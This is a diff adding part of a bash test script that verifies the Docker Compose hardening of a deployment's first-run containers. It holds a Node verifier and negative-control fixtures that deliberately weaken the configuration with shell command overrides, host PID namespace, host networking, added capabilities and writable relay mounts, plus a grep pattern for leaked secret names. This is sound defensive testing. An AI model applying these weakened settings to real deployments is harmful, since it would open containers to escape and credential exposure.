+# compose.yaml requires these release values even to render. They are synthetic and serve only the
+# private render: nothing is built or started from it and no image receives a manifest.
+release_fixture_env() {
+  printf '%s\n' RELEASE_ID=render-check-only "MANIFEST_SHA256=$(printf 'c%.0s' {1..64})" \
+    VITE_DEMOUSD_DEPLOYMENT=render-check-only SPONSOR_GAS_LIMIT=1 SPONSOR_FEE_PER_GAS_LIMIT=1 \
+    SPONSOR_PRIORITY_LIMIT=1 SPONSOR_WALLET_DAY_UNITS=1 ISSUER_MINIMUM_UNITS=1
+}
+stage_list=$(tr '\n' ',' <<< "$stages")
+stage_list=${stage_list%,}
+
+# Reads view.json, default.json and profiles.json from $CHECK_DIRECTORY; prints failing labels.
+render_check() {
+  cat << 'JS'
+import { readFileSync } from 'node:fs'
+import { isDeepStrictEqual as same } from 'node:util'
+
+const directory = process.env.CHECK_DIRECTORY
+if (!directory || !process.env.FIRST_RUN_STAGES) throw new Error('render check inputs')
+const text = (name) => readFileSync(`${directory}/${name}`, 'utf8')
+const read = (name) => JSON.parse(text(name))
+const view = read('view.json')
+const defaults = read('default.json')
+const profiled = read('profiles.json')
+const lines = text('first-run.env').trim().split('\n')
+const env = Object.fromEntries(lines.map((l) => [l.slice(0, l.indexOf('=')),
+  l.slice(l.indexOf('=') + 1)]))
+const { FIRST_RUN_ID: tag, ...stageEnvironment } = env
+const image = `demousd-first-run:${tag}`
+const failures = []
+const check = (label, condition) => condition || failures.push(label)
+const names = (model) => Object.keys(model.services ?? {}).sort()
+const sources = (s) => (s.secrets ?? []).map((x) => (typeof x === 'string' ? x : x.source)).sort()
+const identities = {
+  prepare: { user: '0:0', secrets: ['migrator'] },
+  issue: { user: '1000:1000', secrets: ['issuer', 'service'] },
+  complete: { user: '0:0', secrets: ['migrator', 'service'], groups: ['999'] },
+}
+const stages = process.env.FIRST_RUN_STAGES.split(',').map((s) => s.split(' '))
+const handoff = ['bind', '/etc/demousd/first-run', '/run/first-run', true]
+const mounts = (s) => (s.volumes ?? []).map((v) => [v.type, v.source, v.target, v.read_only])
+
+// Compose writes an unset `command` or `entrypoint` as JSON null: no override, the image's value
+// applies (this image has no command). `[]` or '' is an override that clears it, so only an
+// absent or null command passes, and a null `command` is the only key outside the lists below.
+const noOverride = (value) => value === undefined || value === null
+
+// Exact service keys: any other key (pid, ipc, devices, volumes_from, network_mode, ports, ...)
+// fails. Only key names are printed.
+const stageKeys = ['cap_drop', 'cpus', 'entrypoint', 'environment', 'image', 'init', 'logging',
+  'mem_limit', 'networks', 'pids_limit', 'profiles', 'pull_policy', 'read_only', 'restart',
+  'secrets', 'security_opt', 'tmpfs', 'ulimits', 'user', 'volumes']
+const keyDifference = (s, extra) => {
+  const want = [...stageKeys, ...extra].sort()
+  const have = Object.keys(s).filter((k) => k !== 'command' || s.command !== null).sort()
+  const added = have.filter((k) => !want.includes(k)).map((k) => `+${k}`)
+  return [...added, ...want.filter((k) => !have.includes(k)).map((k) => `-${k}`)].join(' ')
+}
+const checkKeys = (label, s, extra) => {
+  const difference = keyDifference(s, extra)
+  check(`${label} keys ${difference}`, difference === '')
+}
+const hardened = (s) => same(s.cap_drop, ['ALL']) && s.cap_add == null && !s.privileged &&
+  s.pids_limit === 128 && Number(s.cpus) === 1.5 &&
+  same(s.security_opt, ['no-new-privileges:true']) && s.read_only === true &&
+  same(s.tmpfs, ['/tmp:size=64m,noexec,nosuid,nodev']) && s.image === image &&
+  s.pull_policy === 'never' && s.build == null && same(s.profiles, ['first-run']) &&
+  s.restart === 'no' && s.init === true && s.ports == null && s.expose == null &&
+  s.healthcheck == null && s.logging?.driver === 'none' && s.depends_on == null &&
+  same(mounts(s), [handoff]) && same(s.environment, stageEnvironment) && noOverride(s.command)
+
+check('three canonical stages', same(stages.map(([m]) => m), ['prepare', 'issue', 'complete']))
+check('view services', same(names(view), ['db', 'first-run-attempt', 'first-run-complete',
+  'first-run-image', 'first-run-issue', 'first-run-prepare']))
+
+for (const [mode, seconds] of stages) {
+  const s = view.services[`first-run-${mode}`] ?? {}
+  const id = identities[mode] ?? {}
+  const entry = ['timeout', seconds, 'node', '--import', 'tsx', 'deploy/runtime/first-run.ts', mode]
+  check(`${mode} entry`, same(s.entrypoint, entry))
+  check(`${mode} identity`, s.user === id.user && same(s.group_add, id.groups))
+  check(`${mode} secrets`, same(sources(s), id.secrets))
+  check(`${mode} hardening`, hardened(s))
+  checkKeys(mode, s, id.groups ? ['group_add'] : [])
+  check(`${mode} networks`, s.network_mode == null &&
+    same(Object.keys(s.networks ?? {}).sort(), ['edge', 'ledger']))
+}
+
+const reader = view.services['first-run-attempt'] ?? {}
+const reading = ['timeout', '60', 'node', '--import', 'tsx', '--input-type=module', '-e',
+  text('attempt.js')]
+check('attempt entry', same(reader.entrypoint, reading))
+check('attempt identity', reader.user === '1000:1000' && reader.group_add == null &&
+  same(sources(reader), ['service']))
+check('attempt hardening', hardened(reader))
+checkKeys('attempt', reader, [])
+check('attempt networks', reader.network_mode == null &&
+  same(Object.keys(reader.networks ?? {}), ['ledger']))
+
+// infra/container/lint.py's normalization; Compose may re-escape `$` as `$$` in its output.
+const steps = (recipe) => {
+  if (/^\s*#\s*(syntax|escape|check)\s*=/im.test(recipe)) return null
+  const raw = recipe.split('\n')
+  if (raw.some((l) => l.trimStart().startsWith('#') && l.trimEnd().endsWith('\\'))) return null
+  return recipe.replace(/ *\\\n */g, ' ').split('\n').map((l) => l.trim())
+    .filter((l) => l && !l.startsWith('#'))
+}
+const builder = view.services['first-run-image'] ?? {}
+const recipe = (builder.build?.dockerfile_inline ?? '').replaceAll('$$', '$')
+check('builder profile', same(builder.profiles, ['first-run-build']) && builder.image === image)
+check('builder context', builder.build?.context === process.env.SOURCE_ROOT &&
+  builder.build.args == null && builder.build.target == null && builder.build.secrets == null &&
+  builder.build.dockerfile == null && builder.build.network == null)
+check('builder isolation', builder.network_mode === 'none' && builder.secrets == null &&
+  builder.volumes == null && noOverride(builder.entrypoint) && noOverride(builder.command))
+check('builder recipe', same(steps(recipe), text('recipe.txt').trimEnd().split('\n')))
+
+// Both renders share one normalization, so any difference here is semantic.
+check('db matches compose.yaml', same(view.services.db, defaults.services.db))
+check('networks match compose.yaml', same(view.networks, defaults.networks))
+check('secrets', same(Object.keys(view.secrets ?? {}).sort(),
+  ['bootstrap', 'issuer', 'migrator', 'service']) &&
+  Object.entries(view.secrets).every(([n, v]) => same(v, defaults.secrets?.[n])))
+
+// An interpolated render lists only active services: no profile, or an enabled one.
+const app = defaults.services.app ?? {}
+check('default services', same(names(defaults), ['app', 'db', 'proxy']))
+check('profiled services', same(names(profiled), ['app', 'db', 'maintenance', 'proxy']))
+check('app build', app.build?.target == null && app.build?.dockerfile_inline == null &&
+  same(Object.keys(app.build?.args ?? {}).sort(), ['MANIFEST_SHA256', 'VITE_DEMOUSD_DEPLOYMENT']))
+check('app entry', noOverride(app.entrypoint) && noOverride(app.command) && app.user == null)
+
+// The app's mounts, exactly: the public release files and the pool broker relay's directory,
+// both read-only binds of existing host paths. No other service sees the relay. Compose 2.40.3
+// renders `create_host_path: false` as `bind: {}`; an explicit false is accepted too. True (also
+// what short syntax renders), a missing bind, another bind option or another key fails. The
+// static check pins the explicit long syntax in compose.yaml.
+const bindKeys = ['bind', 'read_only', 'source', 'target', 'type']
+const existingHostPath = (v) => same(Object.keys(v).sort(), bindKeys) &&
+  (same(v.bind, {}) || same(v.bind, { create_host_path: false }))
+const exact = (s) => (s.volumes ?? []).map((v) =>
+  [v.type, v.source, v.target, v.read_only, existingHostPath(v)])
+const relay = '/run/demousd-pool-broker'
+check('app mounts', same(exact(app), [
+  ['bind', '/etc/demousd/public', '/run/deployment', true, true],
+  ['bind', relay, '/run/pool-broker', true, true]]))
+check('pool relay app only', Object.entries(profiled.services).every(([name, s]) =>
+  name === 'app' || !(s.volumes ?? []).some((v) => v.source === relay)))
+
+// The relay holds the only path to instance credentials; the app stays on its bridge networks.
+check('app isolation', app.network_mode == null && app.pid == null && app.ipc == null &&
+  !app.privileged && app.extra_hosts == null && app.cap_add?.every((c) =>
+    ['SETUID', 'SETGID', 'DAC_OVERRIDE'].includes(c)) !== false)
+
+for (const label of failures) console.error(`Render check failed: ${label}`)
+process.exitCode = failures.length === 0 ? 0 : 1
+JS
+}
+
+# Synthetic models shaped like `config --format json` output (null unset command and entrypoint,
+# named networks and secrets), then one named MUTATION. Compose's actual output is host-only.
+render_fixture_text() {
+  cat << 'JS'
+import { readFileSync, writeFileSync } from 'node:fs'
+
+const directory = process.env.CHECK_DIRECTORY
+const root = process.env.SOURCE_ROOT
+if (!directory || !root || !process.env.FIRST_RUN_STAGES) throw new Error('fixture inputs')
+const text = (name) => readFileSync(`${directory}/${name}`, 'utf8')
+const lines = text('first-run.env').trim().split('\n')
+const env = Object.fromEntries(lines.map((l) => [l.slice(0, l.indexOf('=')),
+  l.slice(l.indexOf('=') + 1)]))
+const { FIRST_RUN_ID: tag, ...environment } = env
+const image = `demousd-first-run:${tag}`
+const copy = (value) => structuredClone(value)
+const limits = { logging: { driver: 'none' }, pids_limit: 128,
+  security_opt: ['no-new-privileges:true'], ulimits: { core: 0 } }
+
+// Compose 2.40.3 writes `create_host_path: false` as an empty `bind` object.
+const bind = (source, target, read_only, create_host_path) => ({ type: 'bind', source, target,
+  read_only, bind: create_host_path ? { create_host_path } : {} })
+const oneShot = (user, secrets, entrypoint) => ({ ...copy(limits), cap_drop: ['ALL'],
+  command: null, cpus: 1.5, entrypoint, environment: { ...environment }, image, init: true,
+  mem_limit: '805306368', networks: { edge: { gw_priority: 1 }, ledger: null },
+  profiles: ['first-run'], pull_policy: 'never', read_only: true, restart: 'no',
+  secrets: secrets.map((source) => ({ source })), tmpfs: ['/tmp:size=64m,noexec,nosuid,nodev'],
+  user, volumes: [bind('/etc/demousd/first-run', '/run/first-run', true, false)] })
+const identities = { prepare: ['0:0', ['migrator']], issue: ['1000:1000', ['service', 'issuer']],
+  complete: ['0:0', ['service', 'migrator']] }
+const phases = process.env.FIRST_RUN_STAGES.split(',').map((stage) => {
+  const [mode, seconds] = stage.split(' ')
+  const [user, secrets] = identities[mode]
+  const service = oneShot(user, secrets,
+    ['timeout', seconds, 'node', '--import', 'tsx', 'deploy/runtime/first-run.ts', mode])
+  if (mode === 'complete') service.group_add = ['999']
+  return [`first-run-${mode}`, service]
+})
+const reader = oneShot('1000:1000', ['service'], ['timeout', '60', 'node', '--import', 'tsx',
+  '--input-type=module', '-e', text('attempt.js')])
+reader.networks = { ledger: null }
+const builder = { build: { context: root,
+  dockerfile_inline: text('recipe.txt').replaceAll('$', '$$$$') }, cap_drop: ['ALL'],
+  command: null, entrypoint: null, image, logging: { driver: 'none' }, network_mode: 'none',
+  profiles: ['first-run-build'], read_only: true, restart: 'no' }
+const db = { ...copy(limits), command: ['postgres', '-c', 'log_min_error_statement=panic', '-c',
+  'log_error_verbosity=terse'], cpus: 1.5, entrypoint: null, environment: {
+  POSTGRES_DB: 'demousd', POSTGRES_INITDB_ARGS: '--auth-host=scram-sha-256 --auth-local=peer',
+  POSTGRES_PASSWORD_FILE: '/run/secrets/bootstrap' }, healthcheck: { test: ['CMD', 'pg_isready',
+  '-q', '-h', '127.0.0.1', '-d', 'demousd', '-U', 'postgres'], interval: '5s', timeout: '3s',
+  retries: 12 }, image: 'postgres:18.7-trixie', mem_limit: '1073741824',
+  networks: { ledger: null }, restart: 'unless-stopped', secrets: [{ source: 'bootstrap' },
+  { source: 'migrator' }, { source: 'service' }], shm_size: '134217728',
+  stop_grace_period: '1m0s', volumes: [
+    bind(`${root}/deploy/init.sql`, '/docker-entrypoint-initdb.d/10-demousd.sql', true, true),
+    bind('/srv/demousd/postgres', '/var/lib/postgresql', undefined, false)] }
+const networks = { edge: { name: 'demousd_edge', ipam: {} },
+  ledger: { name: 'demousd_ledger', internal: true, ipam: {} } }
+const secretFiles = (list) => Object.fromEntries(list.map((name) =>
+  [name, { name: `demousd_${name}`, file: `/run/demousd/${name}` }]))
+const app = { ...copy(limits), build: { context: root, dockerfile: 'Dockerfile',
+  args: { MANIFEST_SHA256: 'c'.repeat(64), VITE_DEMOUSD_DEPLOYMENT: 'render-check-only' } },
+  cap_add: ['SETUID', 'SETGID', 'DAC_OVERRIDE'], command: null, entrypoint: null,
+  image: 'demousd-app:render-check-only',
+  volumes: [bind('/etc/demousd/public', '/run/deployment', true, false),
+    bind('/run/demousd-pool-broker', '/run/pool-broker', true, false)] }
+const proxy = { ...copy(limits), command: null, entrypoint: null, image: 'caddy:2.10.2-alpine' }
+const maintenance = { ...copy(limits), command: null, image: 'demousd-app:render-check-only',
+  entrypoint: ['node', '--import', 'tsx', 'deploy/runtime/catch-up.ts'],
+  profiles: ['maintenance'], user: '1000:1000' }
+const released = ['admin', 'bootstrap', 'issuer', 'migrator', 'service', 'sponsor']
+const view = { name: 'demousd', services: { ...Object.fromEntries(phases),
+  'first-run-attempt': reader, 'first-run-image': builder, db: copy(db) },
+  networks: copy(networks), secrets: secretFiles(['bootstrap', 'issuer', 'migrator', 'service']) }
+const defaults = { name: 'demousd', services: { app: copy(app), db: copy(db), proxy: copy(proxy) },
+  networks: copy(networks), secrets: secretFiles(released) }
+const profiled = { name: 'demousd', services: { app: copy(app), db: copy(db),
+  maintenance: copy(maintenance), proxy: copy(proxy) }, networks: copy(networks),
+  secrets: secretFiles(released) }
+const stage = (name) => view.services[`first-run-${name}`]
+const mutations = {
+  canonical: () => {},
+  'command absent': () => Object.entries(view.services)
+    .forEach(([name, s]) => name.startsWith('first-run-') && delete s.command),
+  'prepare command empty': () => { stage('prepare').command = [] },
+  'issue command shell': () => { stage('issue').command = ['sh', '-c', 'id'] },
+  'complete command string': () => { stage('complete').command = 'id' },
+  'attempt command': () => { stage('attempt').command = ['--print'] },
+  'prepare host pid': () => { stage('prepare').pid = 'host' },
+  'builder command': () => { stage('image').command = [] },
+  'db memory': () => { view.services.db.mem_limit = '2147483648' },
+  'db command': () => { view.services.db.command.push('-c', 'listen_addresses=*') },
+  'db published port': () => { view.services.db.ports = [{ target: 5432, published: '5432' }] },
+  'ledger not internal': () => { delete view.networks.ledger.internal },
+  'extra network': () => { view.networks.host = { name: 'host', external: true } },
+  'default maintenance': () => { defaults.services.maintenance = copy(maintenance) },
+  'default first run': () => { defaults.services['first-run-prepare'] = copy(stage('prepare')) },
+  'profiled first run': () => { profiled.services['first-run-image'] = copy(builder) },
+  'secret file': () => { view.secrets.issuer.file = '/run/demousd/sponsor' },
+  'app command': () => { defaults.services.app.command = ['sh'] },
+  'app relay writable': () => { defaults.services.app.volumes[1].read_only = false },
+  'app explicit host path false': () => [defaults, profiled].forEach((model) =>
+    model.services.app.volumes.forEach((v) => { v.bind = { create_host_path: false } })),
+  'app relay created': () => { defaults.services.app.volumes[1].bind.create_host_path = true },
+  'app public created': () => { defaults.services.app.volumes[0].bind.create_host_path = true },
+  'app relay bind absent': () => { delete defaults.services.app.volumes[1].bind },
+  'app relay propagation': () => { defaults.services.app.volumes[1].bind.propagation = 'rshared' },
+  'app relay extra key': () => { defaults.services.app.volumes[1].consistency = 'cached' },
+  'app relay socket file': () => {
+    defaults.services.app.volumes[1].source = '/run/demousd-pool-broker/relay.sock'
+  },
+  'maintenance relay': () => {
+    profiled.services.maintenance.volumes = [
+      bind('/run/demousd-pool-broker', '/run/pool-broker', true, false)]
+  },
+  'app host network': () => { defaults.services.app.network_mode = 'host' },
+  'app added capability': () => { defaults.services.app.cap_add.push('NET_ADMIN') },
+}
+const mutate = mutations[process.env.MUTATION]
+if (!mutate) throw new Error('unknown mutation')
+mutate()
+for (const [name, model] of [['view', view], ['default', defaults], ['profiles', profiled]]) {
+  writeFileSync(`${directory}/${name}.json`, JSON.stringify(model))
+}
+JS
+}
+
+# The same verifier on those models: the canonical form passes and each semantic difference fails
+# with the named check. This tests the verifier, not Compose's actual normalization.
+render_node() {
+  /usr/bin/env -i PATH="$PATH" HOME="$tmp" CHECK_DIRECTORY="$tmp/fixture" SOURCE_ROOT="$PWD" \
+    FIRST_RUN_STAGES="$stage_list" MUTATION="${MUTATION:-}" node --input-type=module -
+}
+render_controls=0
+render_case() {
+  local name=$1 want=$2 got status=0
+  render_fixture_text | MUTATION=$name render_node || fail "render fixture: $name"
+  got=$(render_check | render_node 2>&1) || status=$?
+  if [[ -z $want ]]; then
+    [[ $status == 0 && -z $got ]] || fail "render verifier refused a canonical model: $name"
+  else
+    if [[ $status != 1 ]] || ! has "$got" "Render check failed: $want"; then
+      fail "render control passed: $name"
+    fi
+    render_controls=$((render_controls + 1))
+  fi
+}
+if command -v node > /dev/null; then
+  mkdir "$tmp/fixture"
+  first_run_env render-fixture > "$tmp/fixture/first-run.env"
+  printf '%s\n' "$reviewed_recipe" > "$tmp/fixture/recipe.txt"
+  printf '%s\n' "$reviewed_script" > "$tmp/fixture/attempt.js"
+  render_case canonical ''
+  render_case 'command absent' ''
+  render_case 'prepare command empty' 'prepare keys +command'
+  render_case 'issue command shell' 'issue keys +command'
+  render_case 'complete command string' 'complete keys +command'
+  render_case 'attempt command' 'attempt keys +command'
+  render_case 'prepare host pid' 'prepare keys +pid'
+  render_case 'builder command' 'builder isolation'
+  render_case 'db memory' 'db matches compose.yaml'
+  render_case 'db command' 'db matches compose.yaml'
+  render_case 'db published port' 'db matches compose.yaml'
+  render_case 'ledger not internal' 'networks match compose.yaml'
+  render_case 'extra network' 'networks match compose.yaml'
+  render_case 'default maintenance' 'default services'
+  render_case 'default first run' 'default services'
+  render_case 'profiled first run' 'profiled services'
+  render_case 'secret file' 'secrets'
+  render_case 'app command' 'app entry'
+  render_case 'app relay writable' 'app mounts'
+  render_case 'app explicit host path false' ''
+  render_case 'app relay created' 'app mounts'
+  render_case 'app public created' 'app mounts'
+  render_case 'app relay bind absent' 'app mounts'
+  render_case 'app relay propagation' 'app mounts'
+  render_case 'app relay extra key' 'app mounts'
+  render_case 'app relay socket file' 'app mounts'
+  render_case 'maintenance relay' 'pool relay app only'
+  render_case 'app host network' 'app isolation'
+  render_case 'app added capability' 'app isolation'
+  note "Render verifier controls refused: $render_controls."
+else
+  note 'Skipped: node unavailable for the render verifier fixtures.'
+fi
+note 'Static first-run package checks passed (source and local process only; no container).'
+[[ $mode != --static ]] || exit 0
+
+# Host: Docker engine on this machine. Containers have no network, secret or handoff.
+: "${FIRST_RUN_ID:?set the first-run image tag}"
+[[ $FIRST_RUN_ID =~ ^[a-zA-Z0-9][a-zA-Z0-9_.-]{0,127}$ ]] || fail 'FIRST_RUN_ID'
+image=demousd-first-run:$FIRST_RUN_ID
+command -v timeout > /dev/null || fail 'timeout unavailable for container checks'
+[[ -S /var/run/docker.sock ]] || fail 'engine socket /var/run/docker.sock'
+
+# A private, otherwise empty CLI configuration. Plugins load only from these reviewed install
+# directories: Docker Desktop's bundle on macOS, Homebrew on Apple silicon, and the docker-ce
+# package and manual system locations on Linux. The caller's ~/.docker is never read.
+plugin_directories=(/Applications/Docker.app/Contents/Resources/cli-plugins
+  /opt/homebrew/lib/docker/cli-plugins /usr/local/lib/docker/cli-plugins
+  /usr/local/libexec/docker/cli-plugins /usr/lib/docker/cli-plugins
+  /usr/libexec/docker/cli-plugins)
+mkdir "$tmp/docker-config"
+plugin_list=
+for directory in "${plugin_directories[@]}"; do
+  [[ -d $directory ]] || continue
+  plugin_list+="${plugin_list:+, }\"$directory\""
+done
+printf '{ "cliPluginsExtraDirs": [%s] }\n' "$plugin_list" > "$tmp/docker-config/config.json"
+docker=(/usr/bin/env -i HOME="$tmp" DOCKER_CONFIG="$tmp/docker-config"
+  PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+  docker --host unix:///var/run/docker.sock)
+"${docker[@]}" compose version > /dev/null 2>&1 ||
+  fail 'docker CLI or Compose plugin not found in the system PATH or reviewed plugin directories'
+if [[ $mode == --build ]]; then
+  "${docker[@]}" buildx version > /dev/null 2>&1 ||
+    fail 'Buildx plugin not found in the reviewed plugin directories'
+fi
+first_run_env "$FIRST_RUN_ID" > "$tmp/first-run.env"
+view_compose=(compose --env-file "$tmp/first-run.env" -f "$view" --project-directory "$PWD"
+  -p demousd)
+if [[ $mode == --build ]]; then
+  "${docker[@]}" "${view_compose[@]}" --profile first-run-build build first-run-image ||
+    fail 'operator image build'
+fi
+"${docker[@]}" image inspect "$image" > /dev/null 2>&1 || fail "missing $image"
+inspect() { "${docker[@]}" image inspect --format "$1" "$image"; }
+image_entry='["node","--import","tsx","deploy/runtime/first-run.ts"]'
+[[ $(inspect '{{json .Config.Entrypoint}}') == "$image_entry" ]] || fail 'image entry'
+[[ $(inspect '{{json .Config.Cmd}}') == null ]] || fail 'image command'
+[[ $(inspect '{{json .Config.ExposedPorts}}') == null ]] || fail 'image exposes a port'
+[[ -z $(inspect '{{.Config.User}}') ]] || fail 'image user'
+image_environment=$(inspect '{{json .Config.Env}}')
+if grep -Eq 'MANIFEST|VITE_|DATABASE|SECRET|PRIVATE' <<< "$image_environment"; then
+  fail 'image environment'
+fi
+
+contained() {
+  local code=$1 want=$2 label=$3 got status=0
+  shift 3
+  got=$(timeout 120 "${docker[@]}" run --rm --pull never --network none --log-driver none \
+    --read-only --tmpfs /tmp:rw,size=64m,noexec,nosuid,nodev --cap-drop ALL \
+    --security-opt no-new-privileges:true --pids-limit 128 --memory 768m \
+    --env-file "$tmp/first-run.env" "$@" 2>&1) || status=$?
+
+  # An unavailable engine, missing image or timeout is not a refusal.
+  [[ $status == "$code" && $got == "$want" ]] || fail "$label (exit $status; output withheld)"
+}
+stage() {
+  local label=$1 want=$2 user=$3 name=$4 groups=()
+  shift 4
+  [[ $name != complete ]] || groups=(--group-add 999)
+  contained 1 "First run refused: $want" "$label" --user "$user" ${groups[@]+"${groups[@]}"} \
+    "$@" --entrypoint timeout "$image" "$(seconds_for "$name")" node --import tsx \
+    deploy/runtime/first-run.ts "$name"
+}
+
+contained 0 '' 'image contents' --entrypoint /bin/sh "$image" -c 'cd /app &&
+  test ! -e release.json && test ! -e web/dist && test ! -e deploy/first-run &&
+  test ! -e deploy/HANDOFF.md && test ! -e server/main/deploy-contract-v1 &&
+  test ! -e .dockerignore && test -z "$(find . -path ./node_modules -prune -o \( \
+    -name "*.test.ts" -o -name "*.test-support.ts" -o -name ".env*" -o -name tests \) -print)"'
+contained 0 '' 'timeout and setpriv' --entrypoint /bin/sh "$image" -c \
+  'command -v timeout >/dev/null && command -v setpriv >/dev/null'
+contained 124 '' 'phase deadline exit status' --entrypoint timeout "$image" 1 sleep 5
+contained 1 'First run refused: arguments' 'image entry without a stage' "$image"
+contained 1 'First run refused: arguments' 'stage with an extra argument' --user 0:0 \
+  --entrypoint timeout "$image" 150 node --import tsx deploy/runtime/first-run.ts prepare extra
+contained 1 'First run attempt read refused' 'attempt reader without credential' \
+  --user 1000:1000 --entrypoint timeout "$image" 60 node --import tsx --input-type=module \
+  -e "$reviewed_script"
+
+mkdir "$tmp/handoff"
+chmod 0555 "$tmp/handoff"
+printf 'synthetic\n' > "$tmp/credential"
+chmod 0444 "$tmp/credential"
+empty=(-v "$tmp/handoff:/run/first-run:ro")
+stage 'prepare without handoff' handoff 0:0 prepare
+stage 'prepare with an empty handoff' handoff 0:0 prepare "${empty[@]}"
+stage 'prepare as UID 1000' process 1000:1000 prepare "${empty[@]}"
+stage 'issue with an empty handoff' handoff 1000:1000 issue "${empty[@]}"
+stage 'issue as root' process 0:0 issue "${empty[@]}"
+for name in migrator bootstrap sponsor admin; do
+  stage "issue with readable $name" 'signing process can read other credentials' 1000:1000 \
+    issue "${empty[@]}" -v "$tmp/credential:/run/secrets/$name:ro"
+done
+stage 'complete with an empty handoff' handoff 0:0 complete "${empty[@]}"
+stage 'complete as UID 1000' process 1000:1000 complete "${empty[@]}"
+
+# The reviewed shell entry is outside the build context; mount it read-only from this source.
+shell=(-v "$PWD/deploy/first-run:/app/deploy/first-run:ro" --entrypoint /bin/sh "$image"
+  deploy/first-run)
+contained 1 'First run refused: handoff' 'deploy/first-run as root' --user 0:0 "${shell[@]}"
+contained 1 'First run refused: process' 'deploy/first-run as UID 1000' --user 1000:1000 \
+  "${shell[@]}"
+contained 1 '' 'deploy/first-run with an argument' --user 0:0 "${shell[@]}" extra
+
+# Rendered models stay in this private directory; only failing check names are printed. The view
+# and compose.yaml render through one path (see render_check): the same env file, project
+# directory and name, interpolation and normalization.
+mkdir "$tmp/check"
+cp "$tmp/first-run.env" "$tmp/check/first-run.env"
+printf '%s\n' "$reviewed_recipe" > "$tmp/check/recipe.txt"
+printf '%s\n' "$reviewed_script" > "$tmp/check/attempt.js"
+{
+  cat "$tmp/first-run.env"
+  release_fixture_env
+} > "$tmp/render.env"
+render=(compose --env-file "$tmp/render.env" --project-directory "$PWD" -p demousd)
+"${docker[@]}" "${render[@]}" -f "$view" --profile first-run --profile first-run-build config \
+  --format json > "$tmp/check/view.json" || fail 'view render'
+
+# The wrapper renders the view with first-run.env alone. Require that positively, so a release
+# value that only render.env supplies cannot hide behind the missing-digest refusal below.
+"${docker[@]}" "${view_compose[@]}" --profile first-run --profile first-run-build config \
+  --quiet > /dev/null 2>&1 || fail 'view render with first-run.env only'
+grep -v '^FIRST_RUN_PREFLIGHT_SHA256=' "$tmp/first-run.env" > "$tmp/missing.env"
+if "${docker[@]}" compose --env-file "$tmp/missing.env" -f "$view" --project-directory "$PWD" \
+  -p demousd --profile first-run config --quiet > /dev/null 2>&1; then
+  fail 'view rendered without a handoff digest'
+fi
+"${docker[@]}" "${render[@]}" -f compose.yaml config --format json > "$tmp/check/default.json" ||
+  fail 'default render'
+"${docker[@]}" "${render[@]}" -f compose.yaml --profile maintenance --profile first-run \
+  --profile first-run-build config --format json > "$tmp/check/profiles.json" ||
+  fail 'profiled render'
+chmod 0755 "$tmp/check"
+chmod 0444 "$tmp/check"/*
+render_check | timeout 120 "${docker[@]}" run --rm -i --pull never --network none \
+  --log-driver none --read-only --cap-drop ALL --security-opt no-new-privileges:true \
+  -v "$tmp/check:/check:ro" -e CHECK_DIRECTORY=/check -e FIRST_RUN_STAGES="$stage_list" \
+  -e SOURCE_ROOT="$PWD" --entrypoint node "$image" --input-type=module - ||
+  fail 'rendered Compose model'
+note 'Host first-run package checks passed: image, per-stage, reader and deploy/first-run'
+note 'refusals (no network, secret, database or handoff) and the rendered Compose models.'
